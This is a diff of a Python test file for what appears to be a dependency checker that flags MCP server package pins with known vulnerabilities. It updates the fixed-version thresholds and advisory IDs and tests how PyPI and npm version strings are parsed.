+            (("uvx", "mcp-server-git==V2026.1.14"), "2026.12.5"),
+            (("uvx", "mcp-server-git==v2026.1.14"), "2026.12.5"),
+            (("uvx", "mcp-server-git@V2026.1.14"), "2026.12.5"),
+            (("pipx", "run", "--spec", "mcp-server-git==V2026.1.14", "mcp-server-git"), "2026.12.5"),
+            (("uvx", "mcp-server-git==0!2026.1.14"), "2026.12.5"),
+            (("uvx", "mcp-server-git===V0!2026.1.14"), "2026.12.5"),
+            (("uvx", "mcp-server-fetch==V2026.10.10"), "2026.12.5"),
+            (("uvx", "mcp-server-fetch==0!2026.10.10"), "2026.12.5"),
+            (("uvx", "mcp-server-fetch==00!0.6.1"), "2026.12.5"),
         ):
             with self.subTest(words=words):
                 (text,) = self.said(*words)
                 self.assertIn(f" has a known vulnerability, fixed in {fixed}: ", text)
-        for spec in ("mcp-server-git==V2026.11.27", "mcp-server-git==0!2026.11.27", "mcp-server-git@V2026.12.1",
-                     "mcp-server-fetch==V2026.11.27", "mcp-server-fetch==0!0.6.0", "mcp-server-fetch==V0.6.0"):
+        for spec in ("mcp-server-git==V2026.12.5", "mcp-server-git==0!2026.12.5", "mcp-server-git@V2026.12.6",
+                     "mcp-server-fetch==V2026.12.5", "mcp-server-fetch==0!2026.12.5", "mcp-server-fetch==V2027.1.1"):
             with self.subTest(spec=spec):
                 self.assertEqual(self.said("uvx", spec), [])
 
@@ -1543,8 +1644,8 @@ class PinsSpelledAsTheirRegistryAllows(unittest.TestCase):
         for suffix in ("-1", "_post1", ".rev1", ".post1", "post1", "-post-1", ".r1", "r1", ".POST1", ".post",
                        ".post1.dev1", "-1.dev2", ".post1+local"):
             with self.subTest(suffix=suffix):
-                self.assertEqual(self.said("uvx", f"mcp-server-git==2026.11.27{suffix}"), [])
-                self.assertIs(version_before(f"2026.11.27{suffix}", "2026.11.27", advisories.PYPI), False)
+                self.assertEqual(self.said("uvx", f"mcp-server-git==2026.12.5{suffix}"), [])
+                self.assertIs(version_before(f"2026.12.5{suffix}", "2026.12.5", advisories.PYPI), False)
                 # of a version below the fix it is below the fix too
                 self.assertEqual(len(self.said("uvx", f"mcp-server-git==2026.11.11{suffix}")), 1)
 
@@ -1552,8 +1653,8 @@ class PinsSpelledAsTheirRegistryAllows(unittest.TestCase):
         for suffix in ("rc1", ".rc1", "-RC.1", "a1", "b2", "c3", "_alpha", ".beta.2", "pre1", "-preview-1", ".dev1",
                        "dev", "_DEV_3", "rc1.post1", "a1.dev1", "rc1-1"):
             with self.subTest(suffix=suffix):
-                self.assertEqual(len(self.said("uvx", f"mcp-server-git==2026.11.27{suffix}")), 1)
-                self.assertIs(version_before(f"2026.11.27{suffix}", "2026.11.27", advisories.PYPI), True)
+                self.assertEqual(len(self.said("uvx", f"mcp-server-git==2026.12.5{suffix}")), 1)
+                self.assertIs(version_before(f"2026.12.5{suffix}", "2026.12.5", advisories.PYPI), True)
 
     def test_to_npm_a_hyphen_still_starts_a_pre_release(self):
         for version in ("0.1.16-1", "0.1.16-rc.1", "0.1.16-post1", "0.1.16-0"):
@@ -1570,7 +1671,7 @@ class PinsSpelledAsTheirRegistryAllows(unittest.TestCase):
 
     def test_a_pinned_version_that_cannot_be_compared_counts_as_affected(self):
         for name, about in (("mcp-remote", "(CVE-2025-6514; "), ("@modelcontextprotocol/inspector", "GHSA-3xgv-mvj6-"),
-                            ("@modelcontextprotocol/server-filesystem", "(GHSA-rq2p-q7c4-6g27; ")):
+                            ("@modelcontextprotocol/server-filesystem", "(GHSA-74fx-4rhc-wgcp, GHSA-6ffx-f875-85xq; ")):
             for version in ("9" * 19 + ".0.0", "0." + "9" * 19 + ".0", "1.0." + "9" * 40 + "-rc.1"):
                 with self.subTest(name=name, digits=len(version)):
                     (text,) = self.said("npx", "-y", f"{name}@{version}")  # once, for a package with two entries too
